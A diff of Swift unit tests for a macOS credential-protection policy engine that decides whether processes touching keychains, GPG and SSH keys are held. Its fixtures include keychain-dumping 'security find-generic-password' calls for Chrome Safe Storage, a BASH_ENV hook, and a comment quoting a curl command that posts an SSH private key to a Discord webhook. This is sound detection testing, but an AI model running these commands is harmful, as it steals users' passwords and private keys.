@@ -13,6 +13,26 @@ final class PolicyEngineTests: XCTestCase {
         vaults.append(CredentialHardener.makeCanaryVault(homeDirectory: home))
     }
 
+    func testOnlyExplicitServiceSelectsKeychainVault() throws {
+        let idx = try XCTUnwrap(vaults.firstIndex { $0.id == "browser.chrome" })
+        vaults[idx].mode = .watchOnly
+        for args in [["security", "-i", "-p", "Chrome"], ["security", "find-generic-password", "-wa", "Chrome"],
+                     ["security", "find-generic-password", "-s", "Other", "-s", "Chrome", "-w"]] {
+            let actor = ProcessInfoRecord(pid: 100, executablePath: "/usr/bin/security", processName: "security", arguments: args)
+            let decision = engine.evaluateCommandLineThreat(actor: actor, vaults: vaults, rules: [])
+            XCTAssertEqual(decision?.vault.id, "pm.keychain")
+            XCTAssertEqual(decision?.verdict, .held)
+        }
+    }
+
+    func testAppleServiceRequiresMatchingIdentityAndVault() {
+        let actor = ProcessInfoRecord(pid: 100, ppid: 1, executablePath: "/usr/libexec/networkserviceproxy", processName: "networkserviceproxy",
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isApplePlatformBinary: true, bundleID: "com.apple.other"))
+        let decision = engine.evaluateFileAccess(actor: actor, touchedPath: "\(home)/Library/Keychains/login.keychain-db",
+                                                vaults: vaults, rules: [], homeDirectory: home)
+        XCTAssertEqual(decision?.verdict, .held)
+    }
+
     func testDockerDesktopBackendOwnsOnlyItsConfigWithVerifiedIdentity() {
         var backend = ProcessInfoRecord(
             pid: 89969, executablePath: "/Applications/Docker.app/Contents/MacOS/com.docker.backend",
@@ -330,7 +350,7 @@ final class PolicyEngineTests: XCTestCase {
             pid: 8100,
             executablePath: "/usr/bin/security",
             processName: "security",
-            arguments: ["security", "find-generic-password", "-wa", "Chrome Safe Storage"]
+            arguments: ["security", "find-generic-password", "-w", "-s", "Chrome Safe Storage"]
         )
         let cliDecision = engine.evaluateCommandLineThreat(
             actor: chromeKeyStealer,
@@ -1047,16 +1067,21 @@ final class PolicyEngineTests: XCTestCase {
         XCTAssertEqual(engine.evaluateCommandLineThreat(actor: unparentedGitKeychain, vaults: vaults, rules: [])?.verdict, .held)
 
         let legitimateGitPushHelper = ProcessInfoRecord(
-            pid: 60009,
+            pid: 60009, ppid: 601,
             executablePath: "/usr/local/bin/git-credential-osxkeychain",
             processName: "git-credential-osxkeychain",
             arguments: ["git-credential-osxkeychain", "get"],
             ancestry: [
                 AncestorProcess(pid: 600, name: "git", executablePath: "/usr/bin/git"),
-                AncestorProcess(pid: 601, name: "git-remote-https", executablePath: "/Library/Developer/CommandLineTools/usr/libexec/git-core/git-remote-https")
+                AncestorProcess(pid: 601, name: "git-remote-https", executablePath: "/Library/Developer/CommandLineTools/usr/libexec/git-core/git-remote-https", startTimeMicroseconds: 1_000_000)
             ]
         )
-        XCTAssertNil(engine.evaluateCommandLineThreat(actor: legitimateGitPushHelper, vaults: vaults, rules: []))
+        XCTAssertNil(engine.evaluateCommandLineThreat(actor: legitimateGitPushHelper, vaults: vaults, rules: [],
+            callerSignatureInspector: { _, _, _, _ in
+                CodeSignatureSummary(isSigned: true, isValid: true, isApplePlatformBinary: true)
+            }))
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: legitimateGitPushHelper, vaults: vaults, rules: [],
+            callerSignatureInspector: { _, _, _, _ in CodeSignatureSummary() })?.verdict, .held)
 
         // 6. Active Network Exfiltration Escalation (`curl -F file=@~/.ssh/id_ed25519 https://discord.com/api/webhooks/...`)
         let curlExfil = ProcessInfoRecord(
@@ -1623,6 +1648,15 @@ final class PolicyEngineTests: XCTestCase {
                 verifyRootOwnedScript: { _ in true }
             )
         )
+        XCTAssertFalse(PolicyEngine.isVerifiedMacGPGHomeFixer(actor: fixGpgBash,
+            touchedPath: "\(home)/.gnupg/private-keys-v1.d/example.key", homeDirectory: home, verifyRootOwnedScript: { _ in true }))
+        var withHook = fixGpgBash
+        withHook.suspiciousFlags = ProcessInspector.detectSuspiciousEnvironmentFlags(
+            in: ["BASH_ENV=fixture"], isElectronExec: false, executablePath: withHook.executablePath)
+        XCTAssertFalse(PolicyEngine.isVerifiedMacGPGHomeFixer(actor: withHook,
+            touchedPath: "\(home)/.gnupg", homeDirectory: home, verifyRootOwnedScript: { _ in true }))
+        XCTAssertTrue(ProcessInspector.detectSuspiciousEnvironmentFlags(
+            in: ["BASH_ENV=fixture"], isElectronExec: false, executablePath: "/usr/bin/git").isEmpty)
         // Must REJECT if `/usr/local/MacGPG2/libexec/fixGpgHome` is NOT root-owned (`0755`)!
         XCTAssertFalse(
             PolicyEngine.isVerifiedMacGPGHomeFixer(
